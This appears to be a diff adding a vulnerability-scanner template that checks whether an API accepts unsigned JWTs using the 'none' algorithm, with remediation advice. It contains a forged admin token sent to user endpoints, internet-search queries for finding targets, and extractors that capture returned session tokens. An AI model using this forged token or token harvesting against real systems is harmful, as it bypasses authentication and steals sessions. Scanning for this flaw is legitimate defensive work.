@@ -1,0 +1,77 @@
+id: wanaware-api-jwt-none-algorithm
+
+info:
+  name: JWT None Algorithm Accepted
+  author: wanaware
+  severity: critical
+  description: |
+    The API accepts JSON Web Tokens signed with the "none" algorithm, meaning no
+    signature verification is performed. An attacker can craft an arbitrary JWT
+    with any claims (including admin roles or other users' identities) by setting
+    alg=none and omitting the signature. This completely bypasses authentication
+    and authorization controls.
+  reference:
+    - https://auth0.com/blog/critical-vulnerabilities-in-json-web-token-libraries/
+    - https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2015-9235
+  tags: jwt,auth,authentication,bypass,critical
+  classification:
+    cve-id: CVE-2015-9235
+    cwe-id: CWE-345
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N
+    cvss-score: 9.1
+    epss-score: 0.91
+  metadata:
+    verified: true
+    max-request: 4
+    shodan-query: 'http.html:"jwt" "authorization"'
+    fofa-query: 'body="jwt" && body="token"'
+    remediation: |
+      1. Always explicitly whitelist accepted algorithms server-side — never accept
+         "none" or allow the algorithm to be specified by the client.
+      2. In Node.js (jsonwebtoken): pass `algorithms: ['RS256']` to verify().
+      3. In Python (PyJWT): pass `algorithms=['RS256']` and never set
+         `options={'verify_signature': False}` in production.
+      4. In Java (jjwt): use `.verifyWith(key).build()` — do not call
+         `setAllowedClockSkewSeconds` without a signing key.
+      5. Rotate all tokens if the endpoint was reachable without auth.
+
+http:
+  # Token with alg=none, claims: {"sub":"admin","role":"admin"}
+  # eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0 = {"alg":"none","typ":"JWT"}
+  # eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9 = {"sub":"admin","role":"admin"}
+  - method: GET
+    path:
+      - "{{BaseURL}}/api/user"
+      - "{{BaseURL}}/api/me"
+      - "{{BaseURL}}/api/profile"
+      - "{{BaseURL}}/api/v1/user"
+    headers:
+      Authorization: "Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9."
+      Content-Type: application/json
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        words:
+          - "401"
+          - "unauthorized"
+          - "invalid token"
+          - "signature"
+        condition: or
+        part: body
+        negative: true
+        case-insensitive: true
+
+    extractors:
+      - type: regex
+        regex:
+          - '"token"\s*:\s*"([^"]{20,})"'
+          - '"access_token"\s*:\s*"([^"]{20,})"'
+          - '"session"\s*:\s*"([^"]{10,})"'
+        group: 1
+        name: returned-token
+        part: body
